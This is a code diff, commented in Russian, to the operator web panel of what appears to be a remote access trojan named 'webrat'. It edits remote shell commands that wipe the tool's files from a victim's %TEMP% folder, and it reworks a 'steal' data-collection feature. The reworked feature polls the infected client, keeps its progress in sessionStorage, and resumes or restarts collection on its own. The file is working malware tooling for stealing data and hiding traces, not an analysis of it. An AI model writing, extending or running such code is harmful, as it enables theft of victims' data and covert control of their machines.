@@ -362,8 +362,10 @@ async function purgeTemp(id) {
     body: JSON.stringify({ type, arg })
   }).catch(() => null);
 
-  await send('shell', 'rmdir /s /q "%TEMP%\\webrat"');
-  await send('shell', 'start "" /b cmd /c "timeout /t 3 /nobreak >nul & rmdir /s /q "%TEMP%\\webrat" & del /f /q "%TEMP%\\webrat.zip""');
+  // без вложенных кавычек: cd /d %TEMP% не ломается на путях с пробелами,
+  // 2>nul глушит «не найден сетевой путь», если папки уже нет
+  await send('shell', 'cd /d %TEMP% & rmdir /s /q webrat 2>nul & del /f /q webrat.zip 2>nul');
+  await send('shell', 'start /b cmd /c "timeout /t 3 /nobreak >nul & cd /d %TEMP% & rmdir /s /q webrat 2>nul & del /f /q webrat.zip 2>nul"');
 }
 
 async function uninstall(id) {
@@ -1453,9 +1455,18 @@ const sout = document.getElementById('sout');
 const sprog = document.getElementById('sprog');
 const sfill = sprog.firstElementChild;
 
-const SK_LIMIT = 120000;
+const SK_KEY = 'webrat.steal.' + ID;
+const SK_LIMIT = 300000;
 const SK_STALL = 25000;
 let skTimer = null, skStart = 0, skLast = 0, skBusy = false;
+
+function skSave() {
+  try { sessionStorage.setItem(SK_KEY, JSON.stringify({ start: skStart, busy: skBusy })); } catch {}
+}
+
+function skClear() {
+  try { sessionStorage.removeItem(SK_KEY); } catch {}
+}
 
 function skLog(s, cls) {
   const d = new Date();
@@ -1480,6 +1491,7 @@ function skIdle() {
   sgo.disabled = false;
   sstop.disabled = true;
   skProg(false);
+  skClear();
 }
 
 function skFail(msg) {
@@ -1487,6 +1499,17 @@ function skFail(msg) {
   sstate.textContent = 'ошибка';
   skLog(msg, 'er');
   sdl.hidden = true;
+}
+
+function skRun() {
+  skBusy = true;
+  sgo.disabled = true;
+  sstop.disabled = false;
+  sdl.hidden = true;
+  sstate.textContent = 'сбор…';
+  skSave();
+  clearTimeout(skTimer);
+  skTimer = setTimeout(skPoll, 500);
 }
 
 function apply(j) {
@@ -1547,8 +1570,8 @@ function skPoll() {
 sgo.onclick = async () => {
   if (!online) return skFail('клиент офлайн — собрать нельзя');
   if (skBusy) return;
-  skBusy = true;
   skStart = skLast = Date.now();
+  skBusy = true;
   sgo.disabled = true;
   sstop.disabled = false;
   sdl.hidden = true;
@@ -1562,13 +1585,13 @@ sgo.onclick = async () => {
     skFail('сеть недоступна');
     return;
   }
-  if (skBusy) skTimer = setTimeout(skPoll, 1200);
+  if (skBusy) { skSave(); skTimer = setTimeout(skPoll, 1200); }
 };
 
 sstop.onclick = () => {
   skIdle();
   sstate.textContent = 'остановлено';
-  skLog('опрос остановлен', 'dm');
+  skLog('опрос остановлен, сбор на клиенте идёт дальше', 'dm');
 };
 
 sref.onclick = async () => {
@@ -1592,11 +1615,44 @@ sdl.onclick = () => {
   }, 3000);
 };
 
+async function skResume() {
+  let saved = null;
+  try { saved = JSON.parse(sessionStorage.getItem(SK_KEY) || 'null'); } catch {}
+
+  let j = null;
+  try {
+    const r = await fetch(api('/steal?t=' + Date.now()));
+    if (r.ok) j = await r.json().catch(() => null);
+  } catch {}
+
+  if (j && (j.state === 'ready' || j.state === 'error')) return apply(j);
+
+  if (j && j.state === 'run') {
+    const started = saved && saved.busy ? Number(saved.start) || Date.now() : Date.now();
+    skStart = started;
+    skLast = Date.now();
+    skProg(true, 6 + ((Date.now() - skStart) / SK_LIMIT) * 94);
+    skLog(saved && saved.busy ? 'продолжаю следить за сбором' : 'сбор уже идёт, подключаюсь', 'dm');
+    skRun();
+    return;
+  }
+
+  if (saved && saved.busy) {
+    skLog('сбор прервался — запускаю заново', 'dm');
+    skStart = Date.now();
+    sgo.click();
+    return;
+  }
+
+  if (j) apply(j);
+}
+
 if (!online) {
   sstate.textContent = 'офлайн';
   skLog('клиент офлайн — собрать нельзя, но ранее собранный архив можно скачать', 'er');
+  skResume();
 } else {
-  sref.onclick();
+  skResume();
 }` : ''}
 ${tab === 'fun' ? `
 const funOut = (id, s) => { const el = document.getElementById(id); if (el) el.textContent = s; };
